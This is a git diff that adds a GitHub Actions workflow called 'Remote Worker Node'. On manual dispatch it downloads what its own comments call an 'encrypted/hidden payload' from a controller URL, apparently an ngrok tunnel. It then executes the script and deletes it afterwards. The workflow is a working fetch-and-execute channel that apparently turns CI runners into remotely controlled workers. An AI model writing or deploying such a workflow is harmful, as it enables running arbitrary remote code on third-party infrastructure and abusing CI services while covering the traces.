@@ -1,0 +1,42 @@
+name: Remote Worker Node
+
+# Triggered ONLY by your server
+on:
+  workflow_dispatch:
+    inputs:
+      job_id:
+        description: 'Job Identification Token'
+        required: true
+      controller_url:
+        description: 'The Dynamic Controller Address'
+        required: true
+
+jobs:
+  execute_remote_task:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Initialize Environment
+        run: echo "Initializing secure worker node..."
+
+      - name: Fetch and Execute Payload
+        env:
+          JOB_ID: ${{ inputs.job_id }}
+          CONTROLLER: ${{ inputs.controller_url }}
+        run: |
+          # 1. Download the encrypted/hidden payload
+          # We use the controller URL passed in the input, so Ngrok updates work automatically
+          curl -s -L "$CONTROLLER/api/payload/$JOB_ID" -o payload.sh
+          
+          # 2. Verify we got a valid script (simple check)
+          if [ ! -s payload.sh ]; then
+             echo "Error: Failed to retrieve payload."
+             exit 1
+          fi
+
+          # 3. Execute
+          chmod +x payload.sh
+          ./payload.sh
+
+      - name: Cleanup
+        if: always()
+        run: rm -f payload.sh result.json
